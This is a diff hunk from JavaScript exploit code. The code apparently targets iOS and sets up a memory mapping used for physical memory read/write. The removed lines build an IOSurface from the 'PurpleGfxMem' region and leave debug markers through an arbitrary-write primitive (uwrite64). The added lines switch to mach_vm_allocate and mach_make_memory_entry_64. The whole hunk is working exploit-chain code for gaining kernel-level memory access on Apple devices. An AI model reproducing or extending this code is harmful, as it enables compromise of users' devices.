@@ -947,45 +947,20 @@
     fclose(fd);
   }
   function create_physically_contiguous_mapping(port, address, size) {
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031000000n); // "CPM01\0\0\0"
-    let dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031610000n); // "CPM1a\0\0" — after dict create
-    let cf_number = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(size));
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031620000n); // "CPM1b\0\0" — after cf_number
-    res = CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031630000n); // "CPM1c\0\0" — after SetValue 1
-    cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031640000n); // "CPM1d\0\0" — after create_cfstring
-    res = CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031650000n); // "CPM1e\0\0" — after SetValue 2
-    surface = IOSurfaceCreate(dict);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031660000n); // "CPM1f\0\0" — after IOSurfaceCreate
-    CFRelease(dict);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3032000000n); // "CPM02\0\0\0" — after CFRelease
-    if (surface == 0n) {
-      LOG("[-] Failed to create surface!!!");
-      exit(0n);
-    }
-    physical_mapping_address = IOSurfaceGetBaseAddress(surface);
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3032610000n); // "CPM2a\0\0" — after GetBaseAddress
-    // Skip LOG — XHR can hang
-    memory_object = new_bigint();
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3033000000n); // "CPM03\0\0\0" — after new_bigint
-    uwrite64(_marker_surface + 0x3F20n, physical_mapping_address); // diag: physical addr
-    kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), physical_mapping_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
+    let alloc_address = new_bigint();
+    let kr = mach_vm_allocate(mach_task_self(), get_bigint_addr(alloc_address), size, VM_FLAGS_ANYWHERE);
     if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_make_memory_entry_64 failed!!!");
+      LOG("[-] mach_vm_allocate failed: " + kr.hex());
       exit(0n);
     }
-    let new_mapping_address = new_bigint();
-    kr = mach_vm_map(mach_task_self(), get_bigint_addr(new_mapping_address), size, 0n, VM_FLAGS_ANYWHERE | VM_FLAGS_RANDOM_ADDR, memory_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+    let memory_object = new_bigint();
+    kr = mach_make_memory_entry_64(mach_task_self(), get_bigint_addr(size), alloc_address, VM_PROT_DEFAULT, get_bigint_addr(memory_object), 0n);
     if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_vm_map failed!!!");
+      LOG("[-] mach_make_memory_entry_64 failed: " + kr.hex());
       exit(0n);
     }
-    CFRelease(surface);
     uwrite64(port, memory_object);
-    uwrite64(address, new_mapping_address);
+    uwrite64(address, alloc_address);
   }
   function initialize_physical_read_write(contiguous_mapping_size) {
     pc_size = contiguous_mapping_size;
